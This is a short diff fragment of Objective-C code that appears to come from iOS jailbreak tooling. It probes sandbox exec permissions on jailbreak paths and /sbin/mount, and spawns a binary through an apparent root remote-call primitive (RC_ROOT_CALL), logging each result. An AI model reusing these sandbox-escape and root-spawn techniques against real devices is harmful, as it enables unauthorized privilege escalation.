+                long aBundleId = fnAccess(bi1.fileSystemRepresentation, 1);
+                int fdId = fnOpen(bi1.fileSystemRepresentation, 0);
+                if (fdId >= 0 && fnClose) fnClose(fdId);
+                int sbExecJb = fnSandboxCheck ? fnSandboxCheck(NULL, "process-exec*", 0x40000000u, mCopyJb.fileSystemRepresentation) : -99;
+                int sbExecId = fnSandboxCheck ? fnSandboxCheck(NULL, "process-exec*", 0x40000000u, bi1.fileSystemRepresentation) : -99;
+                int sbExecMount = fnSandboxCheck ? fnSandboxCheck(NULL, "process-exec*", 0x40000000u, "/sbin/mount") : -99;
+                // Check launchd sandbox-free label swap for dtdeviceinfod? Just log sandbox_check results now.
+                RCLog(logger, @"RC DUO FS CHECK accessJb=%ld accessBid=%ld openBidFd=%d sbExecJb=%d sbExecBid=%d sbExecMount=%d errno=%d",
+                      aMountJb, aBundleId, fdId, sbExecJb, sbExecId, sbExecMount, errno);
+            }
+            // Also test spawning t_id via posix_spawnp or after chdir("/") with absolute path (control for cwd):
+            long long cwdRc = -1;
+            {
+                NSString *dirOnly = [bi1 stringByDeletingLastPathComponent];
+                void (*fnChdir)(const char *) = (void (*)(const char *))dlsym(hSys, "chdir");
+                if (fnChdir) fnChdir(dirOnly.fileSystemRepresentation);
+                arguments[0]=pidAddr; arguments[1]=sb2+0x100; arguments[2]=0; arguments[3]=0;
+                arguments[4]=sb2+0x200; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+                RC_ROOT_CALL(spawnFn, 6, @"spawn:t_id_after_chdir");
+                cwdRc = (long long)result;
+            }
+            RCLog(logger, @"RC DUO CHDIR SPAWN rc=%lld", cwdRc);
         }
     }
     RCLog(logger, @"RC DUO ROOT BATCH rcB(bpath)=%lld rcD(jbdir)=%lld rcG(gta)=%lld rcM(mount)=%lld rcN(netstatDYLD)=%lld",
